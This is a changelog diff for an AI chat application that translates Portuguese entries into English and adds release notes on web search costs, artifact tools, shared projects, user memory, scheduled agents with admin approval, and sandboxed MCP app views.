-- **Instruções da organização** (`orgInstructions`, até 8.000 caracteres): entram em todo turno como uma
-  mensagem de sistema, pelo registro de context providers do turno (`registerTurnContextProvider`), nas
-  três rotas de turno.
-- **Trilha de auditoria de admin** (`admin_audit`, `GET /api/admin/audit?cursor`): toda mutação de admin
-  (admins, catálogo MCP, política de ferramentas, escopo de template, templates e skills globais,
-  endpoints de modelo, configurações) grava uma linha na mesma transação da mudança, com o ator como hash
-  (o `user_hash` dos logs), nunca o e-mail. Paginação do mais novo para o mais antigo. Fecha a lacuna G8
-  do modelo de ameaças.
-- **Página de Custos para admins** (`#/costs`, item **Custos** na barra lateral, só para admins): custo
-  **faturado** desta instalação lido das system tables do Databricks, com o **token OBO do próprio
-  admin** no SQL Warehouse do app. Quatro visões: por **recurso** (infra com a tag `ai_prism_app`, o
-  App por `usage_metadata.app_name` e o Model Serving por endpoint), por **modelo**, por **pessoa**
-  (só chamadas de IA) e por **tag** (tags passadas no deploy). Seletor de período (7/30/90 dias ou
-  intervalo de até 366 dias), gráfico com a paleta de tokens (`ChartBlock`) e **exportação CSV** da
-  tabela na tela (com proteção contra injeção de fórmula). Mesma fórmula do dashboard `ai-costs`
-  (`usage_context['application']='ai-prism'` em `system.serving.endpoint_usage`), então os números
-  batem para o mesmo período (± arredondamento). Textos em EN, pt-BR e es
+- **Search cost in the usage meter.** Each answered search writes a `web_search` row in the ledger,
+  with the provider that answered (Brave USD 5 and Tavily USD 8 per 1,000 searches; MCP unpriced
+  until the admin sets `tool:web_search[:<provedor>]` or `WEB_SEARCH_PRICE_PER_1K_USD`). A cancelled
+  turn writes nothing. `docs/adr/0008-fixed-cost-ledger-rows.md`.
+- **Search status for the admin.** `GET /api/admin/web-search/status` (chain, per-backend state, key
+  presence, last 24 h) and `POST /api/admin/web-search/verify` (one real search per backend, counts
+  only, at most 1 every 10 s). They never show a key or a query.
+- **Web search card in the admin Tools.** The "Busca na Web" group returns to the Tools tab,
+  with the `web-search` policy switch and the resolved chain in rows, one per
+  entry (managed MCP, external MCP, Brave, Tavily, SearXNG, in the configured order), each
+  with its state for the signed-in admin: available, not yet verified, no permission or nonexistent service,
+  search tool not identified, no key, quota exhausted or unavailable. The
+  entry the next search tries first shows as "Em uso". MCP rows show service and
+  tool; key rows show only whether the key is configured, never its value. Honest overall states
+  when the chain is empty: off (policy), off (kill-switch), off
+  (`WEB_SEARCH_BACKEND=off`), invalid `WEB_SEARCH_BACKEND` and no backend configured. Each row has
+  its own Verify button, which runs ONE real search on that entry only and shows only the result
+  count (with an explicit message for the 10 s limit, for changed configuration and for
+  failure). It also shows the permissions denied in the last 24 h
+  (in-memory, for this app instance). `client/src/components/WebSearchAdminCard.jsx`.
+- **Globe icon on the `web_search` and `web_fetch` chips.**
+- **Artifacts through function-calling** (`server/artifactTools.js`): the model can now create and
+  revise decks, spreadsheets and documents by calling a tool — `create_deck`, `create_spreadsheet`,
+  `create_document`, `update_deck`, `update_spreadsheet`, `update_document` — on top of the Prism
+  engines: the per-slide HTML slide generator (`deckHtmlGenerate.js`, in the selected design system,
+  with no brand path), the spreadsheet model (`sanitizeSpreadsheet` + `materializeWorkbook` from
+  `shared/sheetModel`, the same one as the `.xlsx` export) and the document model
+  (`sanitizeDocument` + `renderDocx` from `docx-export.js`). The tools are offered only on turns
+  with the matching capability (deck / spreadsheet / document) and go last in the list, without
+  changing the position of the others. A `create_deck` streams `deck_stream_start`/`deck_slide`
+  while the chip runs, and the card appears where the tool was called; the slide calls enter the
+  ledger with `kind = 'artifact'` and add to the cost of the answer.
+- **Staging until the answer commits** (`server/artifactPersist.js`, ADR-W2-2-c): an artifact tool
+  never writes a row while it runs. The sanitized block stays in an in-memory stage for the turn and
+  becomes a `prism-block` fence right after the call marker; `commitTurnAnswer` writes the row in
+  the same transaction as the answer. A cancelled turn leaves no artifact row from a tool (nor a
+  ledger row). No duplicates per turn: the same repeated call is a single artifact; a second
+  `create_*` with the same title (or a second `update_*` of the same source) replaces the staged
+  version; the limit of 6 artifacts per answer is checked before generating; and a block of the same
+  family that the model also writes in the text (including a `deck-outline`) is discarded — any
+  number of stray `deck-outline` blocks, with no fixed limit on passes, and one that cannot be cut
+  out is neutralized, so that no plan reaches the deck expansion.
+- **`update_*` creates a new version**: it reads the caller's own artifact (read filtered by owner;
+  another user's id answers "not found", leaking nothing; the id is normalized to the canonical
+  BIGINT form — `"7"`, `"007"` and `7` are the same source — and an id outside the BIGINT range
+  never reaches the database) and writes a new artifact with the change; the original row is not
+  changed, so the previous answer keeps showing what it showed and a regenerate does not apply the
+  same revision twice. `update_X` is only offered when the chat already has an X, and its
+  description lists the ids and titles of those artifacts (the history re-sent to the model does not
+  carry the block ids). Tool errors (invalid argument, not found) come out as
+  `tool_result.status = 'error'` without taking the turn down.
+- **`scripts/bench/explain.sql`**: runs `EXPLAIN (ANALYZE, BUFFERS)` of Q1–Q7 with the app's current SQL, as a role
+  reached by RLS (`-v bench_role`; stops if the role is superuser or `BYPASSRLS`) and with the caller's three settings
+  (`app.user_email`, `app.is_admin`, `app.user_groups`), printed before each plan; always with rollback.
+- **`scripts/bench/seed.sql`** (with `seed_user.sql` and `seed_project.sql`) and **`scripts/bench/hnsw-bench.mjs`**: the
+  deterministic synthetic data (`setseed(0.4213)`, 64 centroids of 1024 dimensions, project shared per group) and the
+  HNSW recall bench against a ground truth computed in JS from the raw vectors (`mulberry32(4213)` queries); they are the
+  source of truth for the setup in §4.6/§4.7.
+- **`npm run loadtest -- --chat`** now measures the first token: the `chat: envio → 1º token` and
+  `chat: meta → 1º token (S3)` lines appear per stage, outside the request total.
+- **`chat.turn` root span** (`server/turn.js`): each turn (`/api/chat`, `/continue`, `/regenerate`)
+  opens `chat.turn{session.id, route, model, caps, status, request_id}`, the parent of every `llm.call` and
+  `tool.call` in the turn (and of the intent, embedding and title calls), so one trace is one turn.
+  `status` is `ok`, `error`, `cancelled` (the client left) or `rejected` (4xx before streaming, such as
+  `409 turn_in_flight`). It is also recorded for cancelled turns, with `saved` (`false` when nothing was
+  written). A model failure in the middle of the turn marks the span as `error`. Like the other spans, it never carries
+  prompt text or an email address. Trace diagnosis in `docs/operations.md` §6.7.
+- **`request_id` in the `meta` SSE event** of `/api/chat`: the same `x-request-id` as the response and the log
+  lines, to find the trace and logs of a specific response.
+- **Projects (backend)** (`/api/projects`, migration `0005_projects`): a project groups conversations,
+  instructions and reference files and is shared with people and groups in the workspace, with the roles
+  owner > manage > view (`server/access.js`). Viewers read and post in the project's conversations; manage edits
+  name, description, instructions, files and members (up to manage); only owner grants or removes owner and deletes the
+  project (which deletes its conversations). At least one person always remains as owner. Routes: project CRUD,
+  members (`kind` user or group), files (extracted text, up to 25 MB and 10 per upload, 50 per
+  project) and conversations in the project (bring one of your own; taking it back out is up to the creator with manage+; a
+  new conversation can start in the project with `projectId` on `POST /api/chat`). In a project conversation,
+  rewriting what is already there (editing a prompt, regenerating, switching the version, answering the questions,
+  compacting) requires manage or owner; view reads and posts new turns (403 otherwise). The interface comes in W3-2.
+- **Who is responding**: `GET /api/sessions/:id` returns `busy: { since, by }`, with the email of whoever
+  sent the turn in progress, and `role` (the caller's role in the conversation's project).
+- **Editable memory across conversations** (`GET/POST/PATCH/DELETE /api/memory`, migration `0006_user_memories`):
+  each user keeps short facts about themselves (up to 200 entries of 500 characters, with a category), and can
+  list, edit, and delete one or all of them (`DELETE /api/memory`, "esquecer tudo"). Only the owner reads and
+  writes their own rows (RLS `aip_owner` on `user_memories`; admins get no access). A learned fact can point to
+  the chat it came from only if the user can see that chat (their own, or a project chat they are a member of).
+  The UI arrives in W3-3.
+- **Extraction after the turn** (`server/memory.js`): once the response has been saved and sent (`done`), the
+  cheap intent-classifier model reads **only the user's message** and stores up to 3 facts; repeated facts are
+  ignored. It only runs on short messages with a first-person cue that don't look like pasted text (quote, code
+  block, email header), and it does not run on regenerate. It runs off the TTFT path, on all three turn routes,
+  through a new registry of end-of-turn hooks (`registerTurnCompletionHook` in `server/turn.js`); a canceled or
+  failed turn extracts nothing. The cost goes into the ledger with kind `memory`.
+- **Injection into the turn** through the context-provider registry (`registerTurnContextProvider`): at most 10
+  entries and 1,500 tokens, most recent first, with the limits enforced on the server. The count is conservative
+  per writing system (ASCII 0.5 token per character; accented letters, Cyrillic, Arabic 1; CJK, kana, hangul,
+  Thai, Devanagari 2; emoji 4), so Chinese, Japanese, or Korean do not exceed the cap; an entry that does not
+  fit whole is cut to fit.
+- **Conversation retention** (`PUT /api/admin/settings`, `retentionDays`, off by default): the admin sets N days
+  (1 to 3650) and a daily sweep (`server/retention.js`) deletes every conversation with no activity for more than
+  N days (the most recent of the conversation's update, the last message, and the last deck, spreadsheet, or
+  document edit), along with messages, tools, embeddings, decks, spreadsheets, documents, and images (including
+  the files in the UC Volume). The `usage_ledger` cost rows stay, without the link to the conversation. The sweep
+  runs one at a time across all instances (`pg_try_advisory_xact_lock`), at most once a day, spares conversations
+  with a turn in progress, and records the counts in the log and in the audit trail. `RETENTION_SWEEP=off`
+  turns the sweep off (docs/operations.md §6.8).
+- **Organization instructions** (`orgInstructions`, up to 8,000 characters): they enter every turn as a system
+  message, through the turn's context-provider registry (`registerTurnContextProvider`), on all three turn
+  routes.
+- **Admin audit trail** (`admin_audit`, `GET /api/admin/audit?cursor`): every admin mutation (admins, MCP
+  catalog, tool policy, template scope, global templates and skills, model endpoints, settings) writes a row in
+  the same transaction as the change, with the actor as a hash (the logs' `user_hash`), never the email.
+  Pagination from newest to oldest. Closes gap G8 of the threat model.
+- **Costs page for admins** (`#/costs`, **Costs** item in the sidebar, admins only): **billed**
+  cost of this installation read from the Databricks system tables, with the **admin's own OBO token**
+  on the app's SQL Warehouse. Four views: by **resource** (infra with the `ai_prism_app` tag, the
+  App by `usage_metadata.app_name` and Model Serving by endpoint), by **model**, by **person**
+  (AI calls only) and by **tag** (tags passed at deploy). Period selector (7/30/90 days or a
+  range of up to 366 days), a chart with the token palette (`ChartBlock`) and **CSV export** of the
+  table on screen (with formula injection protection). Same formula as the `ai-costs` dashboard
+  (`usage_context['application']='ai-prism'` in `system.serving.endpoint_usage`), so the numbers
+  match for the same period (± rounding). Text in EN, pt-BR and es
   (`client/src/components/costs/`, `server/costs.js`).
-- **`GET /api/costs`** (`by=resource|model|person|tag`, `from`/`to` em ISO, `tag`) e
-  **`GET /api/costs/meta`**, ambos `auth` + `requireAdmin` (403 para quem não é admin). Toda consulta
-  é parametrizada (período, chave de tag e escopo vão como parâmetros nomeados; a chave de tag precisa
-  ser uma das tags configuradas). Sem `SELECT` nas system tables a resposta é `403 {code:'no_access'}`
-  e a página mostra um estado amigável, não um erro 500; o token nunca vai para o log
+- **`GET /api/costs`** (`by=resource|model|person|tag`, `from`/`to` in ISO, `tag`) and
+  **`GET /api/costs/meta`**, both `auth` + `requireAdmin` (403 for non-admins). Every query
+  is parameterized (period, tag key and scope go as named parameters; the tag key must
+  be one of the configured tags). Without `SELECT` on the system tables the response is `403 {code:'no_access'}`
+  and the page shows a friendly state, not a 500 error; the token never goes to the log
   (`server/routes/costs.js`).
-- **Estúdios com o mesmo painel de IA e o mesmo menu de exportação**: deck, planilha e documento
-  usam um único `StudioAIPanel` (escopo, instrução, imagem de referência, prévia com Aceitar e
-  salvar / Descartar) e um único `StudioExportMenu` (menu acessível por teclado). O painel de IA do
-  documento agora aparece também em telas pequenas (`client/src/components/studio/`).
-- **Progresso do deck ao vivo**: "Criando o slide N de M" durante a geração e "Deck pronto · N
-  slides" no fim. O evento `deck_stream_start` passa a trazer `total` (slides planejados) nos
-  caminhos de outline e das ferramentas `create_deck`/`update_deck`; quando o modelo escreve o deck
-  em linha, o total não é conhecido e a tela mostra "Criando o slide N…".
-- **Status de salvamento visível**: "Salvando… / Salvo / Não foi possível salvar · Tentar de novo"
-  nos três estúdios; uma falha de autosave fica na tela em vez de sumir num toast. As gravações
-  saem uma de cada vez, na ordem (uma requisição antiga e lenta não sobrescreve uma edição mais
-  nova), e "Tentar de novo" grava o estado atual — nunca um rascunho antigo nem uma prévia de IA
-  descartada.
-- **Desfazer exclusão de slide**: excluir não pede confirmação e oferece Desfazer; a oferta dura
-  30 min (também com o estúdio aberto) e sobrevive a um reload da aba (sessionStorage), e o
-  Desfazer grava o slide de volta. A oferta vale só para o conteúdo que esta aba salvou: se o deck
-  mudar em outro lugar (mesmo sem mudar o número de slides), ela é descartada em vez de sobrescrever
-  a versão mais nova. `PATCH /api/decks/:id` passa a devolver o deck como foi gravado.
-- **Breadcrumb do elemento selecionado** no inspetor do slide.
-- **Prévia de gráficos da planilha** com os tipos novos (dispersão, histograma, mapa de calor),
-  desenhada pelo mesmo `ChartBlock` do chat.
-- **Análise mais rica no chat: tabela dinâmica, mapa de calor, dispersão e histograma** (`server/analysis.js`,
-  `shared/chartValue.ts`): ao anexar uma planilha/CSV, ou quando uma tool como Genie/Genie One devolve linhas,
-  o app agora prepara também esses quatro tipos de candidato, calculados das linhas reais (soma por duas
-  dimensões, faixas pela regra de Sturges, pares x/y de duas medidas agrupados pela primeira dimensão). Os
-  candidatos novos vêm DEPOIS dos de barra/pizza/linha, então os ids `candidate_N` que já existiam não mudam;
-  o resultado é determinístico (mesmo arquivo → mesmos ids e números). Sem mapas/geodados.
-- **Blocos de gráfico para os novos tipos nos dois modos** (`server/blocks.js`): `{"type":"chart","ref":"candidate_N"}`
-  resolve para pivot/heatmap/scatter/histogram com os rótulos de eixo/dimensão, e o modo em linha aceita
-  `chartType` `pivot`/`heatmap` (uma série por coluna, célula vazia = `null`), `scatter` (`{x, y}`) e
-  `histogram` (faixas prontas ou `values` brutos, que o servidor agrupa). A política de gráficos ensina os
-  formatos ao modelo. Num pivot em linha, linha ou coluna repetida é SOMADA (a mesma regra da análise), nunca
-  sobrescrita; o histograma conta todos os valores com bordas finitas em qualquer faixa de doubles finitos (de ±Number.MAX_VALUE a subnormais, caindo para menos faixas quando a faixa é estreita demais) e usa quantas casas
-  decimais forem precisas para que cada faixa tenha um rótulo distinto (0,001–0,003…).
-- **Renderização com a paleta dos tokens** (`ChartBlock.jsx`, novo `PivotBlock.jsx`): a tabela dinâmica é uma
-  tabela de verdade (cabeçalhos de linha/coluna, totais, travessão para célula vazia); o mapa de calor é uma
-  grade SVG em rampa entre dois tokens (`--surface-3` → `--chart-1`/`--info`) com o valor em cada célula e
-  legenda menor→maior; a dispersão diferencia grupos por cor E forma; o histograma usa barras contíguas.
-  "Ver dados" e o PNG funcionam nos novos tipos (`chartExport.js` exporta o SVG do mapa de calor).
-- **Gráficos nativos novos na planilha .xlsx** (`server/xlsx-export.js`): `charts[].kind` aceita `scatter`
-  (`c:scatterChart` com xVal/yVal ligados às células), `histogram` (barras com `gapWidth` 0) e `heatmap`
-  (escala de cor nativa por formatação condicional sobre as células de valor).
-- **QA golden de análise** (`scripts/analysis-qa.mjs`, no `npm run qa`): candidatos do CSV de referência
-  comparados com `scripts/fixtures/analysis-candidates.golden.json`, round-trip dos modos 1 e 2, ausência de
-  cor literal e de geodados nos renderizadores, e o .xlsx com os tipos novos reaberto e validado.
-- **CI com branch Lakebase efêmera** (`.github/workflows/lakebase-branch.yml`, `scripts/ci/lakebase-branch.sh`, `scripts/ci/pg-tls-proxy.mjs`): workflow separado do `ci.yml` que cria uma branch `w3-1-<run>` do Lakebase (TTL de 4 h), um banco novo e a role `ai_prism_app` (NOSUPERUSER, NOBYPASSRLS), roda `migrate.mjs up`, as suítes de isolamento (19) e de RLS (16), `down --to 0` e `up` de novo, e apaga a branch num trap (mais uma varredura `always()`). Um guarda de role imprime `current_user`/`rolsuper`/`rolbypassrls` e reprova o job se qualquer flag for verdadeira, para a suíte de RLS nunca passar em silêncio com uma role que ignora as políticas. A exclusão recusa qualquer caminho com `production`. Sem os secrets `LAKEBASE_CI_*` o job é pulado com aviso e fica verde. Testes dos guardas em `tests/lakebaseBranchScript.test.mjs`; runbook em `docs/operations.md` §5 e `CONTRIBUTING.md`.
-- **Tela de Projetos** (`client/src/components/projects/**`, rota `#/projects[/:id]`). Dá interface à API de
-  projetos que já existia: criar, renomear e apagar (a confirmação aparece uma vez e diz que as conversas são
-  apagadas junto); membros (pessoas e grupos) com papéis visualizador, gerente e dono; instruções com contador
-  de caracteres contra o limite que o servidor informa em `GET /api/projects`; arquivos com o estado de cada um
-  (no contexto, parcial ou fora do contexto por orçamento) vindo da API de arquivos, e recusa de tamanho e tipo
-  antes do envio. Nenhum controle aparece para um papel que não pode usá-lo, e uma recusa 403 diz qual papel é
-  preciso e o que fazer, depois lê o projeto de novo (o papel pode ter mudado).
-- **Barra lateral e histórico**: as conversas de um projeto ficam sob o nome dele, com "nova conversa no
-  projeto" e "mover para projeto" (conversas temporárias não têm essa ação). O histórico marca a conversa com o
-  projeto.
-- **Conversa compartilhada**: cada mensagem do usuário mostra quem a enviou (`sent_by`), e "<nome> está
-  respondendo…" aparece enquanto outro membro tem um turno em andamento (`busy.by`); some quando o servidor
-  diz que acabou ou deixa de responder. Quem é visualizador não vê editar nem regenerar. Textos em en, pt-BR e es
-  (domínio novo `projects`), com a seção de projetos do guia do usuário nos três idiomas.
-- **Erro `artifact_read_only` localizado** (`client/src/lib/errors.js`, catálogo `appError.readOnly` em en, pt-BR e
-  es): quando um membro tenta alterar o artefato de outra pessoa em uma conversa de projeto (403), a mensagem
-  diz que ele pode ver e exportar, mas não alterar, e o que fazer.
-- **Conversas de colegas na barra lateral e erro de arquivos** (QA do PR #118): `GET /api/sessions` lista só as
-  conversas do próprio usuário, então as que outros membros criaram em um projeto compartilhado não apareciam.
-  A barra lateral agora lê `GET /api/projects/:id/sessions` de cada projeto (até 20, uma vez por mudança da lista,
-  sem temporizador), agrupa tudo sob o projeto e marca o autor ("de <e-mail>"); nas conversas de outras pessoas não
-  há renomear, apagar nem mover. Uma falha ao ler os arquivos de um projeto agora mostra erro com "Tentar de novo",
-  em vez de "Nenhum arquivo ainda".
-- **Memória nas Configurações**: em Configurações → Preferências há uma seção **Memória** que lista
-  o que o AI Prism lembra sobre você, com a categoria de cada entrada. Dá para adicionar, editar
-  e apagar entradas; as mensagens de duplicada (409), limite de 200 (409) e texto inválido (400)
-  aparecem na própria linha, em português, inglês e espanhol, dizendo o que fazer. **Incluir temas
-  sensíveis** é por entrada: saúde, política, religião e finanças pessoais só podem ser escolhidas
-  com ele ligado, e só então a entrada é usada nas respostas. **Esquecer tudo** pergunta uma única
-  vez (foco preso na janela, Esc cancela, sem envio duplo) e mostra quantas entradas foram apagadas.
-  Se a entrada foi apagada em outro lugar (404), a lista é recarregada em vez de ficar desatualizada.
-- **Aviso de memória ativada**: a memória segue ligada por padrão e a seção diz isso, com o que é
-  lembrado e onde um administrador a desliga. Quando a organização a desliga (403 `memory_disabled`),
-  o usuário vê "Sua organização desativou a memória", sem lista, e ainda pode esquecer tudo; uma
-  falha de carregamento aparece como erro com "Tentar de novo", nunca como lista vazia.
-- **Chave da memória em Ferramentas da organização**: o administrador liga ou desliga
-  `app_tool_policy.memory` (sem linha = ligada). O estado salvo reaparece depois de recarregar, e,
-  se o salvamento falhar, a chave volta ao estado anterior e o erro é mostrado no cartão.
-- Guia do usuário (en, pt-BR, es): nova subseção "Gerenciar sua memória".
-- **Dashboard e alertas de telemetria (OpenTelemetry)**: `dashboards/build.py` gera `dashboards/ai-telemetry.lvdash.json` ("AI Prism — Telemetry") sobre as tabelas `otel_spans` do Unity Catalog para um `catalog.schema` (`--check` falha se o arquivo estiver velho). Aba Telemetria (requisições, 5xx, turnos, chamadas ao gateway, rotas, modelos, ferramentas com p95) e aba "Falhas e trace" (falhas dos últimos 7 dias com `trace_id` e filtro que lista todos os spans do trace).
-- **Alertas SQL A2 e A7 no bundle** (`databricks.yml`): A2 = mais de 5% de respostas 5xx/302/401 em `/api/*` em 10 min; A7 = mais de 10% de turnos `chat.turn` em `error` em 30 min (SLO S4). Cada um devolve `last_failing_trace_id`. Nascem pausados (`telemetry_alerts_pause`); variáveis `telemetry_catalog`/`telemetry_schema`.
-- **`scripts/telemetry/enable.sh`**: liga a exportação de telemetria para o Unity Catalog em UM app nomeado. Exige `--profile` e `--app`, recusa `ai-prism`, valida identificadores e não imprime segredos. Lê o app antes e mescla, porque `databricks apps update --json` substitui o spec inteiro (recursos e escopos se perdiam).
-- **Chats temporários.** No menu **+** do compositor, **Chat temporário** abre uma conversa que não deixa
-  rastro: não gera embeddings nem índice de mensagens, não ensina nada à memória, nunca aparece na busca
-  (vetorial) nem no Histórico, e é apagada quando o usuário sai (nova conversa, outra conversa ou fechar a
-  aba). Se a aba morrer antes do delete chegar, uma varredura apaga o chat após 24 h sem atividade, com a
-  retenção ligada ou não. A barra lateral e o topo do chat mostram um cadeado e **Temporário**
-  (pt-BR, en, es). O flag `chat_sessions.ephemeral` só é definido na criação e nunca muda; um chat temporário
-  não entra em projeto (400 `ephemeral_in_project`). O admin vê apenas uma contagem de chats temporários
-  iniciados (`GET /api/admin/ephemeral-chats`), sem id, título, usuário nem conteúdo. Migration `0011`
-  (coluna, trigger de imutabilidade, regra do sweep nas políticas `aipr_*` e uma política de INSERT na
-  auditoria só para a linha de contagem). Docs em EN, pt-BR e es.
-- **Esforço de raciocínio por mensagem** no seletor de modelo: **Padrão**, **Baixo**, **Médio** ou **Alto**,
-  só para os modelos que o AI Gateway realmente aceita (16 modelos do catálogo, definidos a partir de uma
-  sonda ao vivo: `scripts/probe/reasoning-effort.mjs`, documentada em `docs/operations.md` §6.9). O
-  campo `reasoning_effort` vale para `/api/chat`, `/continue` e `/regenerate`; um valor inválido devolve
-  400 `invalid_reasoning_effort` com mensagem no idioma da interface, e um valor para um modelo sem a
-  flag é descartado sem erro. Em **Padrão**, o corpo enviado ao gateway é idêntico ao de antes. O
-  esforço nunca chega ao classificador de intenção, ao título nem à geração de imagem.
-- **Modelo de dados dos agentes agendados (parte 1 de 6).** A migração `0015_agents` cria as tabelas `agents` e
-  `agent_runs` com segurança por linha (dono, administrador e a identidade do agendador, que lê apenas agentes
-  aprovados e nenhuma outra tabela). A aprovação é imposta pelo próprio banco: qualquer mudança na definição de
-  um agente aprovado ou pendente o devolve a rascunho, desligado; as colunas de aprovação só mudam com a
-  permissão de administrador; e ligar um agente sem aprovação válida falha no banco. Também entram a validação
-  da definição (limites, ferramentas, modelo do catálogo, MCP apenas da classe `databricks`, nada mais frequente
-  que de hora em hora), o cálculo da próxima execução por fuso IANA (com as regras de horário de verão) e a
-  camada de dados com a decisão do administrador gravada junto com a trilha de auditoria na mesma transação.
-  Nada executa ainda: não há rotas, agendador nem interface, e a funcionalidade continua desligada (ADR 0017).
-- **Núcleo da execução sem navegador dos agentes agendados (parte 2 de 6).** Um agente aprovado agora pode rodar
-  um turno de chat sem ninguém ao teclado: o modelo e as ferramentas rodam como o service principal do app, os
-  dados passam pela identidade de segurança por linha do dono e o custo cai no taxímetro do dono com
-  `kind = 'scheduled'` (e, no gateway, `usage_context` com o tipo de execução e os ids do agente e da execução,
-  nunca um e-mail). A execução relê a aprovação, confere o modelo e as ferramentas contra a política e o catálogo
-  de hoje, e só oferece ao modelo o que o agente listou: sem Python, sem conexões pessoais do dono, sem memórias,
-  skills autorais ou recuperação de histórico. Qualquer conexão MCP pessoal é recusada com
-  `sp_no_user_credentials`. Um timeout, o teto de custo ou um desligamento interrompem o turno, gravam o gasto no
-  taxímetro e a resposta parcial com um aviso; o resultado guarda só códigos, nunca texto de mensagem. As três
-  rotas de turno não mudam. Nada dispara a execução ainda: o agendador e as rotas vêm nas próximas partes, e a
-  funcionalidade continua desligada.
-- **Agendador dos agentes agendados (parte 3 de 6).** Cada instância do app agora tem um relógio que, quando
-  `AGENTS_ENABLED=1` e o administrador liga a funcionalidade, pega os agentes aprovados que venceram e executa
-  cada ocorrência uma única vez, mesmo com várias réplicas (ou o container antigo e o novo durante um deploy): o
-  banco decide, com um bloqueio consultivo por transação e uma chave única por agente e horário. Cada execução
-  guarda uma concessão de 120 s renovada a cada 30 s; se o processo morre, a próxima passada de qualquer
-  instância marca a execução como `failed` com `lease_expired` e ela nunca roda de novo. Uma ocorrência perdida
-  por mais de 60 min vira uma linha `skipped/missed` e a agenda segue a partir de agora; perdida por menos, roda
-  uma vez. Códigos permanentes desligam a agenda na hora; três falhas transitórias seguidas também; um sucesso
-  zera a contagem. Tudo guarda só códigos e ids, nunca texto de mensagem. O agendador não existe sem
-  `AGENTS_ENABLED=1` (sem timer e sem consulta ao banco) e a funcionalidade continua desligada por padrão. Rotas e
-  tela vêm nas próximas partes.
-- **Rotas dos agentes agendados e API de aprovação do administrador (parte 4 de 6).** O dono cria, edita, envia
-  para aprovação, ativa, desativa e executa agora os próprios agentes (`/api/agents`); o administrador lista a fila
-  de revisão, aprova, rejeita e revoga, e ajusta as configurações dos agentes (`/api/admin/agents`). Todas as
-  rotas respondem `404 agents_disabled` enquanto o operador não definir `AGENTS_ENABLED=1` (exceto o status). O
-  acesso é só do dono: um agente de outra pessoa responde `404`, igual a um id que não existe. Editar com uma
-  `revision` antiga responde `409`; editar o que foi aprovado devolve o agente a rascunho, desligado. Ativar exige
-  agente aprovado, dentro da validade e a configuração ligada, e calcula a próxima execução; "executar agora"
-  responde `409 busy` enquanto houver uma execução ativa. Aprovar com um hash desatualizado responde `409` e não
-  grava nada; cada decisão e cada mudança de configuração grava uma linha de auditoria. A nova página
-  `docs/agents.md` (com versões em português e espanhol) explica como quem uma execução sem supervisão age e a
-  que dados ela chega: `genie_one` e as ferramentas MCP da classe `databricks` leem com as permissões do service
-  principal, não as do dono. Ainda não há interface nem agendador, e a funcionalidade continua desligada.
-- **Interface dos agentes agendados** (W4-4e). Quando o operador liga `AGENTS_ENABLED=1` e o administrador permite
-  agentes, aparecem a entrada **Agentes** na barra lateral (`#/agents`) e, para administradores, a aba **Agentes** nas
-  Configurações. Sem isso, nada disso existe na tela: o estado vem de `GET /api/agents/status` e, se a chamada falhar,
-  a interface assume "desligado". Quem cria o agente escolhe nome, prompt, modelo, ferramentas e agendamento; instruções,
-  esforço de raciocínio e idioma do resultado ficam em "Avançado". A lista mostra o estado em texto (rascunho,
-  aguardando aprovação, aprovado, agendado, rejeitado, revogado) e permite enviar para aprovação, ativar ou desativar o
-  agendamento, executar agora e abrir o histórico, em que cada execução leva ao chat que ela escreveu. Editar a
-  definição de um agente aprovado ou pendente avisa, antes de salvar, que a aprovação será anulada. O seletor de
-  ferramentas só oferece o que roda sem ninguém presente: busca na web, imagem, deck, planilha, documento, Genie One e
-  serviços MCP do catálogo gerenciados pelo Databricks, para todo dono (admin ou não), vindos de `GET /api/agents/tool-options`;
-  conexões pessoais, compartilhadas ou não verificadas nunca aparecem, e um grupo que a política da organização desligou também não. A aba do
-  administrador mostra a fila de aprovação com a identidade de cada ferramenta ("roda como o app; dados visíveis ao
-  service principal do app"), a diferença para a última versão aprovada vista na sessão, aprovar, rejeitar (com
-  motivo), revogar e a configuração de agentes. Todo erro é mostrado por código, pelos catálogos de idioma, nunca pelo
-  texto do servidor.
-- **`GET /api/agents/tool-options`** (somente leitura, dono). Lista os tipos de ferramenta admitidos (com a política da organização
-  aplicada, pelas mesmas regras de admissão da execução) e só os serviços do catálogo de classe `databricks`. Falha de leitura do
-  catálogo ou da política responde 500 `internal_error`, sem lista parcial.
-- **`POST /api/agents/schedule-preview`** (somente leitura). Devolve a descrição de um agendamento e suas próximas três
-  ocorrências, calculadas pelas mesmas funções do agendador. O navegador só formata esses instantes no fuso escolhido
-  (padrão: o do navegador) e não faz conta de agendamento nem de fuso. Mesmas guardas das demais rotas de agentes
-  (404 `agents_disabled` com a funcionalidade desligada, autenticação, CSRF, limite de corpo); não lê nem grava linhas.
-- **MCP Apps: interfaces interativas das tools MCP dentro do chat.** Quando uma tool MCP que o modelo chamou declara um
-  recurso de interface (`_meta.ui.resourceUri`), o chat mostra, sob a resposta, o botão "Abrir app" com os domínios que
-  o app pode contatar. Abrir carrega a interface da própria tool em um quadro isolado (`sandbox="allow-scripts
-  allow-forms"`, origem opaca) servido por `GET /api/mcp-apps/view/:toolCallId` com uma CSP própria no cabeçalho, feita
-  só com os domínios que o servidor declarou: o app não alcança a página, os cookies nem a API deste aplicativo. As
-  chamadas de tool que o app faz passam pelas mesmas regras de uma chamada do modelo (classe de credencial, política de
-  tools da organização, serviço oculto, token de quem pediu) e pedem confirmação com os argumentos completos; "mensagem"
-  do app só preenche o compositor, sem enviar. No máximo 4 apps por resposta, 3 abertos por página, recurso de até
-  1 MiB; uma tool só para app nunca é oferecida ao modelo. Migração `0016_tool_call_ui_resource` (coluna
-  `chat_tool_calls.ui_resource`). A funcionalidade vem **desligada**: o administrador a liga em Configurações → Tools
-  e o operador pode forçá-la desligada com `MCP_APPS_DISABLED=1`. Nova dependência de cliente
-  `@modelcontextprotocol/ext-apps` fixada em `1.7.5` (ADR 0019). A verificação no gateway real ainda não foi feita.
-  Uma política de CSP com mais de 4096 caracteres é recusada na captura (o resultado simples da tool permanece, código
-  `csp_too_long`), nunca encurtada; e os erros das chamadas de tool de um app são registrados só como código.
+- **Studios with the same AI panel and the same export menu**: deck, spreadsheet and document
+  use a single `StudioAIPanel` (scope, instruction, reference image, preview with Accept and
+  save / Discard) and a single `StudioExportMenu` (keyboard-accessible menu). The document's AI
+  panel now also appears on small screens (`client/src/components/studio/`).
+- **Live deck progress**: "Criando o slide N de M" during generation and "Deck pronto · N
+  slides" at the end. The `deck_stream_start` event now carries `total` (planned slides) on the
+  outline paths and on the `create_deck`/`update_deck` tools; when the model writes the deck
+  inline, the total is not known and the screen shows "Criando o slide N…".
+- **Visible save status**: "Salvando… / Salvo / Não foi possível salvar · Tentar de novo"
